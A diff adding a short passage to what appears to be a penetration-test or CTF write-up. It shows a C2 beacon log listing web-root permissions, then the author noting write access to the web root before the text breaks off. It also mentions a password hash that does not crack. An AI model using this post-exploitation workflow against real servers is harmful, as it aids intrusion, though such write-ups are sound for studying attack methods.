@@ -281,4 +281,37 @@ Ill use the john tool to generate a crackable hash for this database
 
 But this hash does not crack
 
+```python
++-------------------------------------------------------------------------------------+
 
+[27/12 18:10:16] ethan [554a2a98] beacon > cacls C:/inetpub/wwwroot
+[27/12 18:10:16] [*] BOF implementation: cacls
+[27/12 18:10:18] [*] Agent called server, sent [9.00 Kb]
+[27/12 18:10:18] [+] BOF output
+C:\inetpub\wwwroot BUILTIN\Users:(CI)(OI)C
+                   BUILTIN\IIS_IUSRS:(CI)(OI)R
+                   NT SERVICE\TrustedInstaller:F
+                   NT SERVICE\TrustedInstaller:(CI)(OI)(IO)(special access:)
+                                          GENERIC_ALL
+
+                   NT AUTHORITY\SYSTEM:F
+                   NT AUTHORITY\SYSTEM:(CI)(OI)(IO)(special access:)
+                                  GENERIC_ALL
+
+                   BUILTIN\Administrators:F
+                   BUILTIN\Administrators:(CI)(OI)(IO)(special access:)
+                                     GENERIC_ALL
+
+                   BUILTIN\Users:R
+                   BUILTIN\Users:(CI)(OI)(IO)(special access:)
+                            GENERIC_READ
+                            GENERIC_EXECUTE
+
+                   CREATOR OWNER:(CI)(OI)(IO)(special access:)
+                             GENERIC_ALL
+[27/12 18:10:18] [+] BOF finished
+
++--- Task [554a2a98] closed ----------------------------------------------------------+
+```
+
+I have write access to the web root, i sho
